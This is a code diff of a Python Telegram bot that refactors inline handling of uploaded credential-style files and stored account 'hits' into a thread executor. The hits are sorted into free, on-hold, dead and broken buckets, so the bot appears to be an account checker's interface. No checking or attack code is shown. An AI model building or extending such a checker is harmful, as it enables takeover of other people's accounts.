-                    if not fname.lower().endswith((".txt", ".json", ".zip", ".rar")):
-                        tg_send(token, chat_id, "⚠️ Send .txt, .json, .zip, or .rar.")
-                        continue
-                    finfo = tg_api(token, "getFile", {"file_id": doc["file_id"]})
-                    fpath = (finfo.get("result") or {}).get("file_path")
-                    if not fpath:
-                        tg_send(token, chat_id, "❌ Download failed.")
-                        continue
-                    dl = requests.get(f"https://api.telegram.org/file/bot{token}/{fpath}", timeout=60)
-                    inbox_dest = os.path.join(INBOX_DIR, f"{uuid.uuid4().hex[:8]}_{os.path.basename(fname)}")
-                    atomic_write_bytes(inbox_dest, dl.content)
-                    m = tg_send(token, chat_id, f"{random.choice(SPINNER_FRAMES)} <b>Queued</b> <code>{_esc(fname)}</code>...")
-                    mid = (m.get("result") or {}).get("message_id")
-                    threading.Thread(target=animate_check_to_inbox, args=(token, chat_id, mid, inbox_dest, fname), daemon=True).start()
-
+                UI_EXECUTOR.submit(_process_message, token, upd["message"])
             elif "callback_query" in upd:
-                cq = upd["callback_query"]
-                cq_id = cq["id"]
-                frm = cq.get("from") or {}
-                uid = frm.get("id")
-                msg = cq.get("message") or {}
-                chat_id = (msg.get("chat") or {}).get("id")
-                mid = msg.get("message_id")
-                data = cq.get("data") or ""
-                tg_api(token, "answerCallbackQuery", {"callback_query_id": cq_id, "cache_time": 0})
-
-                if data.startswith("home:"):
-                    tg_edit(token, chat_id, mid, build_welcome_text(frm), reply_markup=build_welcome_kb(uid))
-                elif data.startswith("hits:"):
-                    parts = data.split(":")
-                    page = int(parts[1]) if len(parts) > 1 and parts[1].isdigit() else 0
-                    store = read_hits_store_fresh()
-                    ids = list(store.keys())
-                    if not ids:
-                        tg_edit(token, chat_id, mid, "📭 No hits stored in mount yet.", reply_markup=build_welcome_kb(uid))
-                        continue
-                    pages = (len(ids) - 1) // 10 + 1
-                    page = max(0, min(page, pages - 1))
-                    tg_edit(
-                        token, chat_id, mid,
-                        f"🎬 <b>Stored Hits ({len(ids)}) — Page {page + 1}/{pages}</b>",
-                        reply_markup=build_hits_kb(ids, page, 10),
-                    )
-                elif data.startswith("view:"):
-                    parts = data.split(":")
-                    hid = parts[1] if len(parts) > 1 else ""
-                    ret_page = int(parts[2]) if len(parts) > 2 and parts[2].isdigit() else 0
-                    store = read_hits_store_fresh()
-                    rec = store.get(hid)
-                    if not rec:
-                        tg_edit(token, chat_id, mid, "⚠️ Account no longer in mount store.", reply_markup=build_welcome_kb(uid))
-                        continue
-                    txt, kb = build_account_card(rec, return_page=ret_page)
-                    tg_edit(token, chat_id, mid, txt, reply_markup=kb)
-                elif data.startswith("stats:"):
-                    if not is_admin(uid):
-                        tg_api(token, "answerCallbackQuery", {"callback_query_id": cq_id, "text": "Admin only", "show_alert": True})
-                        continue
-                    bc = RUNTIME_STATS["bucket_counts"]
-                    tg_edit(
-                        token, chat_id, mid,
-                        f"📊 <b>Mount Stats</b>\n"
-                        f"• Processed/Removed: <code>{RUNTIME_STATS['files_processed']}/{RUNTIME_STATS['files_removed']}</code>\n"
-                        f"• Hits Added/Rechecked/Removed: <code>{RUNTIME_STATS['hits_added']}/{RUNTIME_STATS['hits_rechecked']}/{RUNTIME_STATS['hits_removed']}</code>\n"
-                        f"• Free/Hold/Dead/Broken: <code>{bc['free']}/{bc['on_hold']}/{bc['dead']}/{bc['broken']}</code>",
-                        reply_markup=build_welcome_kb(uid),
-                    )
-                elif data.startswith("clear:"):
-                    if not is_admin(uid):
-                        tg_api(token, "answerCallbackQuery", {"callback_query_id": cq_id, "text": "Admin only", "show_alert": True})
-                        continue
-                    write_hits_store_fresh({})
-                    tg_edit(token, chat_id, mid, "🧹 Mount hits store cleared.", reply_markup=build_welcome_kb(uid))
+                UI_EXECUTOR.submit(_process_callback_query, token, upd["callback_query"])
 
 def main():
     token = (os.environ.get("BOT_TOKEN") or "").strip()
